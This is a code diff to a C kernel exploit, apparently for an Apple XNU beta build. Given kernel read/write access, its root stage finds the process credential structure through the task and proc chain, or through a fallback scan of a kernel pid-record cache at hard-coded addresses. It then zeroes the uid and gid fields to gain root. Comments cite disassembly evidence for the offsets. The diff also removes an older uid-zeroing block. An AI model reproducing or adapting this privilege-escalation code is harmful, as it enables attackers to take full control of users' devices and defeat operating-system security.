@@ -24,13 +24,36 @@
 #include <pthread.h>
 #include <mach/mach.h>
 
-/* --- XNU 27 structure offsets (verify on device via panic log / kslide) --- */
-#define OFFSET_PROC_UCRED       0xd8   /* proc->p_ucred */
-#define OFFSET_CRED_UID         0x18   /* ucred->cr_uid / cr_svuid / cr_ruid cluster */
-#define OFFSET_CRED_SVUID       0x1c
-#define OFFSET_CRED_RUID        0x20
-#define OFFSET_CRED_EUID        0x24
-#define OFFSET_TASK_BSD_INFO    0x4e8  /* task->bsd_info (task_t) */
+/* --- XNU 27 structure offsets: EMPIRICAL on beta 24K5286g -------------
+ * Provenance: deep_hunt/CRED_OFFSETS_EVIDENCE.md (disasm of work/kernel.macho,
+ * readers/writers cited by VA). supersedes the old guess block. */
+#define OFFSET_PROC_UCRED       0xd8   /* proc->p_ucred - UNVERIFIED hop:
+                                        * in-kernel readers reach cred via
+                                        * [[tpidr+0x410]+8] wrapper (ktype3
+                                        * container -> ktype7 ucred zone) */
+/* uid cluster: geteuid@0xa4a60b0 reads +0x18; getuid@0xa4a607c reads
+ * +0x1c; setuid tails (0xa4a69c4/0xa4a6a28) store 0x18/0x1c/0x20.
+ * NB 0x24 = u16 ngroups (getgroups@0xa4a61dc), NOT a uid field.
+ * gid cluster: reader 0xa4a6174 reads +0x68; setuid stores pair 0x70/0x74
+ * (0x74 low byte acts as a flag - do NOT clobber the byte at 0x74..). */
+#define OFFSET_CRED_UID_A       0x18
+#define OFFSET_CRED_UID_B       0x1c
+#define OFFSET_CRED_UID_C       0x20
+#define OFFSET_CRED_GID_A       0x68
+#define OFFSET_CRED_GID_B       0x70
+#define CRED_FIELD_COUNT        5
+static const uint32_t k_cred_off[CRED_FIELD_COUNT] = {
+    OFFSET_CRED_UID_A, OFFSET_CRED_UID_B, OFFSET_CRED_UID_C,
+    OFFSET_CRED_GID_A, OFFSET_CRED_GID_B,
+};
+/* SUSPECT: every [x,#0x4e8] observed in the setuid tree is a per-cpu
+ * scheduler-lock token off tpidr_el1 (CAS vs globals 0xa9e6708/0xa9e6760),
+ * NOT task->bsd_info. Kept ONLY because no verified alternative hop exists
+ * yet - device-time verification required.
+ * Bootstrap alternative (medium confidence, setugid-core 0xa49a1bc):
+ * pid-record cache arr@0xfffffff00aa32cd0, mask@0xfffffff00aa32cd8;
+ * node layout: u32 pid@+0x10, cred ptr@+0x18 - linear scan for self pid. */
+#define OFFSET_TASK_BSD_INFO    0x4e8  /* SUSPECT - see above */
 #define OFFSET_PORT_KOBJECT     0x80   /* ipc_port->ip_kobject (64-bit ptr) */
 #define OFFSET_PORT_KOBJECT_TYPE 0x88  /* ipc_port->ip_kotype */
 #define PORT_TYPE_TASK          5      /* ikot_task */
@@ -112,6 +135,56 @@ static uint64_t kread_u64(struct krw *k, uint64_t addr) {
     return v;
 }
 
+/* --- bootstrap alt: find self cred via the pid-record cache ------------
+ * Table: arr@0xfffffff00aa32cd0 (ptr array), mask@0xfffffff00aa32cd8.
+ * Node layout proven from setugid-core 0xa49a1bc disasm: u32 pid@+0x10,
+ * cred pointer@+0x18 (loaded on pid match). Linear scan i=0..mask.
+ * Caveat: the cache may be populated on demand per subsystem - if the scan
+ * misses self pid, fall back to the primary task walk. */
+static uint64_t krw_find_cred_pidrec(struct krw *k, uint32_t pid) {
+    uint64_t arr = 0, mask = 0;
+    krw_kread(k, 0xfffffff00aa32cd0ULL + k->kslide, &arr, 8);
+    krw_kread(k, 0xfffffff00aa32cd8ULL + k->kslide, &mask, 8);
+    if (!arr || !mask || mask > 0xffffULL) {
+        fprintf(stderr, "[i] pidrec table unreadable (arr=0x%llx mask=0x%llx)"
+                        " - skip bootstrap\n",
+                (unsigned long long)arr, (unsigned long long)mask);
+        return 0;
+    }
+    printf("[i] pidrec scan: arr=0x%llx mask=0x%llx target pid=%u\n",
+           (unsigned long long)arr, (unsigned long long)mask, pid);
+    for (uint64_t i = 0; i <= mask; i++) {
+        uint64_t node = kread_u64(k, arr + (i << 3));
+        if (!node) continue;
+        uint32_t npid = 0;
+        krw_kread(k, node + 0x10, &npid, 4);
+        if (npid == pid) {
+            uint64_t cred = kread_u64(k, node + 0x18);
+            printf("[+] pidrec hit: node=0x%llx cred=0x%llx\n",
+                   (unsigned long long)node, (unsigned long long)cred);
+            return cred;
+        }
+    }
+    fprintf(stderr, "[-] pidrec: pid %u not in cache (subsystem-scoped?)\n",
+            pid);
+    return 0;
+}
+
+/* --- patch the five empirical cred fields (precise 4-byte writes) ------- */
+static void krw_patch_cred(struct krw *k, uint64_t cred, const char *tag) {
+    uint32_t oldv[CRED_FIELD_COUNT];
+    for (int i = 0; i < CRED_FIELD_COUNT; i++) {
+        oldv[i] = 0xffffffff;
+        krw_kread(k, cred + k_cred_off[i], &oldv[i], 4);
+    }
+    printf("[i] %s cred@0x%llx old: a=%u b=%u c=%u g1=%u g2=%u\n", tag,
+           (unsigned long long)cred, oldv[0], oldv[1], oldv[2], oldv[3],
+           oldv[4]);
+    uint32_t zero = 0;
+    for (int i = 0; i < CRED_FIELD_COUNT; i++)
+        krw_kwrite(k, cred + k_cred_off[i], &zero, 4);
+}
+
 /* --- root stage: walk our own task port -> proc -> cred -> zero uid ----- */
 int krw_root(struct krw *k) {
     if (!k->self_port_addr) {
@@ -134,28 +207,8 @@ int krw_root(struct krw *k) {
     if (!cred) { fprintf(stderr, "[!] null cred from proc\n"); return -5; }
     printf("[+] cred  = 0x%llx\n", cred);
 
-    /* read old cred for the log */
-    uint32_t old_uid = 0, old_svuid = 0, old_ruid = 0, old_euid = 0;
-    krw_kread(k, cred + OFFSET_CRED_UID,      &old_uid,     4);
-    krw_kread(k, cred + OFFSET_CRED_SVUID,    &old_svuid,   4);
-    krw_kread(k, cred + OFFSET_CRED_RUID,     &old_ruid,    4);
-    krw_kread(k, cred + OFFSET_CRED_EUID,     &old_euid,    4);
-    printf("[i] old cred: uid=%u svuid=%u ruid=%u euid=%u\n",
-           old_uid, old_svuid, old_ruid, old_euid);
-
-    /* zero out the uid cluster */
-    uint32_t zeros[8] = {0, 0, 0, 0, 0, 0, 0, 0};
-    krw_kwrite(k, cred + OFFSET_CRED_UID,      zeros, sizeof(zeros));
-    krw_kwrite(k, cred + OFFSET_CRED_SVUID,    zeros, sizeof(zeros));
-    krw_kwrite(k, cred + OFFSET_CRED_RUID,     zeros, sizeof(zeros));
-    krw_kwrite(k, cred + OFFSET_CRED_EUID,     zeros, sizeof(zeros));
-
-    /* scrub code-signing flags on proc (amfi gate) */
-    /* proc->p_csflags offset varies; try common location */
-    uint32_t csflags = 0;
-    krw_kread(k, proc + 0x188, &csflags, 4);  /* tentative p_csflags */
-    krw_kwrite(k, proc + 0x188, &csflags, 4); /* no-op read/write pair to keep */
-    (void)csflags;
+    /* primary path: precise 5-field patch (empirical offsets) */
+    krw_patch_cred(k, cred, "primary");
 
     /* Verify elevation: getuid()/geteuid() are pure syscalls and reflect the
      * patched ucred immediately. Do NOT call setuid(0): it is only permitted
@@ -165,8 +218,23 @@ int krw_root(struct krw *k) {
         printf("[+] uid=0 achieved (confirmed via getuid/geteuid)\n");
         return 0;
     }
+
+    /* fallback: bootstrap via pid-record cache (node cred ptr proven from
+     * setugid-core 0xa49a1bc) - covers the case task->bsd_info/p_ucred hops
+     * are wrong on this build */
+    uint64_t cred2 = krw_find_cred_pidrec(k, (uint32_t)getpid());
+    if (cred2 && cred2 != cred) {
+        krw_patch_cred(k, cred2, "pidrec ");
+        if (getuid() == 0 && geteuid() == 0) {
+            printf("[+] uid=0 achieved via pidrec bootstrap\n");
+            return 0;
+        }
+    }
+
     fprintf(stderr, "[-] cred patch not visible: uid=%u euid=%u "
-                    "(verify ucred offsets / p_ucred freshness vs panic log)\n",
+                    "(verify OFFSET_TASK_BSD_INFO 0x4e8 SUSPECT-hop / "
+                    "OFFSET_PROC_UCRED 0xd8 vs panic log; see "
+                    "CRED_OFFSETS_EVIDENCE.md)\n",
             getuid(), geteuid());
     return -6;
 }
